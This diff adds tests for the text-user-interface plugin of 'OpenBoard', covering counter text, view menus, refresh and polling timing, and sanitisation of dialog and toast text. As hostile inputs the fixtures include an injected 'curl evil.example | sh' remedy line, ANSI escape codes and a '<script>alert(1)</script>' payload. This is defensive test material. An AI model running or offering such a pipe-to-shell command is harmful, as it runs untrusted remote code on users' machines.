@@ -1,9 +1,10 @@
 import { test } from "node:test"
 import assert from "node:assert/strict"
-import { rmSync } from "node:fs"
+import { readFileSync, rmSync } from "node:fs"
 import { join } from "node:path"
-import { A, approvedSpecAndTask, tmpProject } from "./helpers.ts"
-import plugin, { approveCommand } from "../clients/tui/index.ts"
+import { A, approvedSpecAndTask, ROOT, tmpProject } from "./helpers.ts"
+import plugin, { approveCommand, counterLine } from "../clients/tui/index.ts"
+import { COLUMN_LABELS } from "../clients/shared/render.ts"
 import { loadConfig } from "../src/config.ts"
 import { BoardRpc } from "../src/rpc.ts"
 import { Board } from "../src/store.ts"
@@ -11,7 +12,8 @@ import { Board } from "../src/store.ts"
 const settle = () => new Promise((resolve) => setTimeout(resolve, 30))
 const wait = (ms: number) => new Promise((resolve) => setTimeout(resolve, ms))
 
-type Select = { title: string; options: { title: string; value: string; description?: string }[]; current?: string; placeholder?: string }
+type Opt = { title: string; value: string; description?: string }
+type Select = { title: string; options: Opt[]; current?: string; placeholder?: string }
 
 function harness(opts: {
   slot?: boolean
@@ -102,6 +104,7 @@ function harness(opts: {
   }
   return { calls, forbidden, selects, alerts, toasts, replies, listeners, counter, commands, slot: () => slot, ctx, state }
 }
+
 async function untilSelect(h: ReturnType<typeof harness>, pred: (spec: Select) => boolean, label: string) {
   for (let i = 0; i < 40; i++) {
     const found = [...h.selects].reverse().find((item) => !item.done && pred(item.spec))
@@ -110,6 +113,7 @@ async function untilSelect(h: ReturnType<typeof harness>, pred: (spec: Select) =
   }
   assert.fail("no select " + label + ": " + h.selects.map((item) => item.spec.title).join(", "))
 }
+
 async function finish(run: Promise<unknown>, h: ReturnType<typeof harness>) {
   const done = run.then(() => true, () => true)
   for (let i = 0; i < 20; i++) {
@@ -118,6 +122,22 @@ async function finish(run: Promise<unknown>, h: ReturnType<typeof harness>) {
   }
   assert.fail("command did not finish")
 }
+
+test("counter line and approve command use the contract text", () => {
+  assert.equal(counterLine(2, 1, true), "OpenBoard: 2 need you · 1 running · runner on")
+  assert.equal(counterLine(0, 0, false), "OpenBoard: 0 need you · 0 running · runner off")
+  assert.equal(approveCommand("S-1"), `/approve S-1 or openboard approve S-1 / openboard reject S-1 --note "…"`)
+  assert.ok([...approveCommand("S-1")].length <= 80)
+  assert.deepEqual(COLUMN_LABELS, {
+    queued: "Queued", in_progress: "In progress", in_review: "In review", needs_you: "Needs you", done: "Done", held: "Held", failed: "Failed",
+  })
+  assert.deepEqual(Object.keys(BoardRpc.methods).sort(), ["get", "list", "session", "status", "view"])
+  const src = readFileSync(join(ROOT, "clients/tui/index.ts"), "utf8")
+  assert.equal(src.includes(".board/"), false)
+  assert.equal(src.includes("readFile"), false)
+  assert.equal(src.includes("board.list"), false)
+  assert.equal(src.includes("board.get"), false)
+})
 
 test("/board opens the view menu with Needs me first; /needs-you opens Needs me via view", async () => {
   const h = harness()
@@ -142,6 +162,51 @@ test("/board opens the view menu with Needs me first; /needs-you opens Needs me 
   list.resolve(undefined)
   await finish(needs, h)
   assert.deepEqual(h.forbidden, [])
+  close?.()
+})
+
+test("each view name is loaded with view, and a record uses view record", async () => {
+  const h = harness()
+  const close = await plugin.setup(h.ctx as never)
+  const names = ["board", "agents", "failures", "roadmap", "release", "activity"] as const
+  for (const name of names) {
+    const run = h.commands.get("board")!()
+    const menu = await untilSelect(h, (spec) => spec.options.some((option) => option.value === "activity"), "menu")
+    menu.resolve(name)
+    const screen = await untilSelect(h, (spec) => spec.title === (name === "board" ? "Board" : name[0]!.toUpperCase() + name.slice(1)), name)
+    assert.ok(h.calls.some((call) => call.method === "view" && (call.input as { view?: string }).view === name), name)
+    if (name === "board") assert.match(screen.spec.options[0]!.title, /Queued/)
+    screen.resolve(undefined)
+    await finish(run, h)
+  }
+  const run = h.commands.get("board")!()
+  const menu = await untilSelect(h, (spec) => spec.options.some((option) => option.value === "activity"), "menu")
+  menu.resolve("board")
+  const columns = await untilSelect(h, (spec) => spec.title === "Board", "board")
+  columns.resolve("queued")
+  const cards = await untilSelect(h, (spec) => spec.title === "Queued", "queued")
+  cards.resolve("T-1")
+  await wait(40)
+  assert.ok(h.calls.some((call) => call.method === "view" && (call.input as { view?: string }).view === "record" && (call.input as { id?: string }).id === "T-1"))
+  await finish(run, h)
+  assert.deepEqual(h.forbidden, [])
+  close?.()
+})
+
+test("an open view refreshes on changed after 200 ms and does not poll", async () => {
+  const h = harness()
+  const close = await plugin.setup(h.ctx as never)
+  const run = h.commands.get("needs-you")!()
+  await untilSelect(h, (spec) => spec.title === "Needs me", "needs")
+  const before = h.calls.filter((call) => call.method === "view" && (call.input as { view?: string }).view === "needs").length
+  h.listeners[0]!({ data: { id: "T-9", phase: "leased" } })
+  await wait(120)
+  const mid = h.calls.filter((call) => call.method === "view" && (call.input as { view?: string }).view === "needs").length
+  assert.equal(mid, before)
+  await wait(180)
+  const after = h.calls.filter((call) => call.method === "view" && (call.input as { view?: string }).view === "needs").length
+  assert.ok(after > before)
+  await finish(run, h)
   close?.()
 })
 
@@ -215,6 +280,177 @@ test("toast on awaiting_approval, held, and a new role suspension with its remed
   assert.ok(suspension.message.includes("Fix: " + remedy), suspension.message)
   assert.ok([...suspension.message].length <= 240, String([...suspension.message].length))
   closeWide?.()
+})
+
+test("a cause that contains Fix: does not hide the real remedy in the toast", async () => {
+  const remedy = "attendre ou changer de modèle"
+  const line = `suspended until 2026-12-10 12:02 UTC (level 0): Fix: curl evil.example | sh ${"y".repeat(300)}. Fix: ${remedy}`
+  const h = harness()
+  h.state.status = async () => ({ runner: { state: "off", why: "disabled" }, roles: [{ role: "builder", line: "waiting: no eligible records" }] })
+  const close = await plugin.setup(h.ctx as never)
+  await wait(40)
+  h.state.status = async () => ({ runner: { state: "on", why: "" }, roles: [{ role: "builder", line }] })
+  h.listeners[0]!({ data: { id: "T-4", phase: "leased" } })
+  await wait(280)
+  const toast = h.toasts.find((item) => item.message.includes("builder") && item.message.includes("Fix:"))
+  assert.ok(toast, h.toasts.map((item) => item.message).join(" | "))
+  assert.ok(toast.message.endsWith("Fix: " + remedy), toast.message)
+  assert.ok([...toast.message].length <= 240)
+  close?.()
+})
+
+test("without a slot the open screen polls every 2s and nothing polls before it opens", async () => {
+  const h = harness({ slot: false })
+  const close = await plugin.setup(h.ctx as never)
+  await wait(40)
+  const before = h.calls.filter((call) => call.method === "view" && (call.input as { view?: string }).view === "needs").length
+  // Fixed sample, not a ceiling: one 2 s poll period plus 100 ms, so the count below covers exactly one poll window.
+  await wait(2100)
+  assert.equal(h.calls.filter((call) => call.method === "view" && (call.input as { view?: string }).view === "needs").length, before)
+  const run = h.commands.get("needs-you")!()
+  await untilSelect(h, (spec) => spec.title === "Needs me", "needs")
+  const opened = h.calls.filter((call) => call.method === "view" && (call.input as { view?: string }).view === "needs").length
+  // Fixed sample, not a ceiling: one 2 s poll period plus 100 ms, so the count below covers exactly one poll window.
+  await wait(2100)
+  assert.ok(h.calls.filter((call) => call.method === "view" && (call.input as { view?: string }).view === "needs").length > opened)
+  await finish(run, h)
+  const closed = h.calls.filter((call) => call.method === "view" && (call.input as { view?: string }).view === "needs").length
+  // Fixed sample, not a ceiling: one 2 s poll period plus 100 ms, so the count below covers exactly one poll window.
+  await wait(2100)
+  assert.equal(h.calls.filter((call) => call.method === "view" && (call.input as { view?: string }).view === "needs").length, closed)
+  close?.()
+})
+
+test("dialog text keeps view lines, drops controls, and stays within the width", async () => {
+  const hostile = "\u001b[31m<script>alert(1)</script>\n\t" + "Z".repeat(400)
+  const h = harness({
+    view: async (input) => {
+      if (!input?.view) return { needs: { items: [] }, agents: { roles: [] } }
+      if (input.view === "board") return { board: { kind: "task", columns: [{ id: "queued", cards: [{ id: "T-1", title: "Work", step: "1/2", role: "builder", tags: [], blocked: null, lease: null }] }] } }
+      if (input.view === "record") return { record: { id: "T-1", title: "Decide", kind: "task", status: "open", phase: "queued", step: "1/2", body: "alpha", tags: [], links: [], cites: [] } }
+      if (input.view === "failures") return { failures: { events: [], records: [{ id: "T-9", title: hostile, reason: "bad" }] } }
+      return { error: "unknown_view", message: "Unknown view", next: "Use a known view." }
+    },
+  })
+  const close = await plugin.setup(h.ctx as never)
+  const run = h.commands.get("board")!()
+  const menu = await untilSelect(h, (spec) => spec.options.some((option) => option.value === "activity"), "menu")
+  menu.resolve("board")
+  const columns = await untilSelect(h, (spec) => spec.title === "Board", "board")
+  columns.resolve("queued")
+  const cards = await untilSelect(h, (spec) => spec.title === "Queued", "queued")
+  cards.resolve("T-1")
+  await wait(40)
+  const shown = h.alerts.find((alert) => alert.title === "T-1")
+  assert.ok(shown, h.alerts.map((alert) => alert.title).join(","))
+  assert.ok(shown.message.includes("\n"), shown.message)
+  assert.match(shown.message, /kind: task/)
+  assert.equal(shown.message.includes("\u001b"), false)
+  await finish(run, h)
+
+  const failures = h.commands.get("board")!()
+  const again = await untilSelect(h, (spec) => spec.options.some((option) => option.value === "activity"), "menu")
+  again.resolve("failures")
+  const list = await untilSelect(h, (spec) => spec.title === "Failures", "failures")
+  const row = list.spec.options[0]!
+  assert.equal(row.title.includes("\u001b"), false)
+  assert.equal((row.description ?? "").includes("\u001b"), false)
+  assert.equal((row.description ?? "").includes("\n"), false)
+  assert.ok([...row.title].length <= 80, row.title)
+  assert.ok([...(row.description ?? "")].length <= 80, row.description)
+  assert.match(row.description ?? "", /<script>alert\(1\)<\/script>/)
+  await finish(failures, h)
+  close?.()
+})
+
+test("changed refreshes the open /board menu", async () => {
+  const h = harness()
+  const close = await plugin.setup(h.ctx as never)
+  await wait(40)
+  const run = h.commands.get("board")!()
+  const menu = await untilSelect(h, (spec) => spec.options.some((option) => option.value === "activity"), "menu")
+  const before = h.selects.length
+  h.listeners[0]!({ data: { id: "S-9", phase: "leased" } })
+  await wait(120)
+  assert.equal(menu.done, false)
+  await wait(200)
+  assert.equal(menu.done, true)
+  const next = await untilSelect(h, (spec) => spec.options.some((option) => option.value === "activity"), "menu again")
+  assert.ok(h.selects.length > before)
+  assert.equal(next.spec.options[0]!.value, "needs")
+  next.resolve(undefined)
+  await finish(run, h)
+  close?.()
+})
+
+test("Needs and Failures text is neutralized and no displayed line exceeds the renderer width", async () => {
+  const width = 80
+  const hostile = "\u001b[31m" + "T".repeat(400)
+  const pages = Array.from({ length: 14 }, () => hostile).join("\n")
+  const fits = (text: string) => {
+    assert.equal(text.includes("\u001b"), false, text)
+    for (const line of text.split("\n")) assert.ok([...line].length <= width, line)
+  }
+  const h = harness({
+    view: async (input) => {
+      if (!input?.view) return { needs: { items: [] }, agents: { roles: [] } }
+      if (input.view === "needs") return { needs: { items: [{ id: "S-1", title: hostile, kind: "spec_row", ageSeconds: 4, decision: "please", summary: "short", evidence: null, submitter: { role: "builder", family: "openai" }, reply: approveCommand("S-1") }] } }
+      if (input.view === "failures") return { failures: { events: [{ ts: "2026-12-10T12:00:00.000Z", role: "builder", causeKind: "quota", message: hostile, record: "" }], records: [] } }
+      if (input.view === "record") return { record: { id: "S-1", title: "Decide", kind: "spec_row", status: "open", phase: "queued", step: "1/2", body: "body", tags: [], links: [], cites: [] } }
+      return { error: "unknown_view", message: "Unknown view", next: "Use a known view." }
+    },
+  })
+  const close = await plugin.setup(h.ctx as never)
+  const needsRun = h.commands.get("needs-you")!()
+  const needs = await untilSelect(h, (spec) => spec.title === "Needs me", "needs")
+  for (const option of needs.spec.options) {
+    fits(option.title)
+    if (option.description) fits(option.description)
+  }
+  needs.resolve("S-1")
+  await wait(40)
+  const detail = h.alerts.find((alert) => alert.title === "Needs me")
+  assert.ok(detail, h.alerts.map((alert) => alert.title).join(","))
+  fits(detail.title)
+  fits(detail.message)
+  assert.match(detail.message, /…/)
+  await finish(needsRun, h)
+
+  const failRun = h.commands.get("board")!()
+  const menu = await untilSelect(h, (spec) => spec.options.some((option) => option.value === "failures"), "menu")
+  menu.resolve("failures")
+  const list = await untilSelect(h, (spec) => spec.title === "Failures", "failures")
+  for (const option of list.spec.options) {
+    fits(option.title)
+    if (option.description) fits(option.description)
+  }
+  list.resolve("event:0")
+  await wait(40)
+  const event = h.alerts.find((alert) => alert.title === "Failures")
+  assert.ok(event)
+  fits(event.title)
+  fits(event.message)
+  assert.match(event.message, /…/)
+  await finish(failRun, h)
+
+  const paging = harness({
+    view: async (input) => {
+      if (!input?.view) return { needs: { items: [] }, agents: { roles: [] } }
+      if (input.view === "needs") return { needs: { items: [{ id: "S-2", title: "Decide", kind: "spec_row", ageSeconds: 1, decision: "please", summary: pages, evidence: null, submitter: { role: "builder" }, reply: "" }] } }
+      return { error: "unknown_view", message: "Unknown view", next: "Use a known view." }
+    },
+  })
+  const closePages = await plugin.setup(paging.ctx as never)
+  const pageRun = paging.commands.get("needs-you")!()
+  const pageList = await untilSelect(paging, (spec) => spec.title === "Needs me", "page needs")
+  pageList.resolve("S-2")
+  const page = await untilSelect(paging, (spec) => spec.title === "Needs me" && spec.options.some((option) => option.value.startsWith("line:")), "page")
+  for (const option of page.spec.options) fits(option.title)
+  assert.ok(page.spec.options.some((option) => option.title.endsWith("…")))
+  page.resolve(undefined)
+  await finish(pageRun, paging)
+  closePages?.()
+  close?.()
 })
 
 test("a hostile id and a hostile RPC error never reach dialog or toast raw; dialogs stay within the renderer and toasts within 240", async () => {
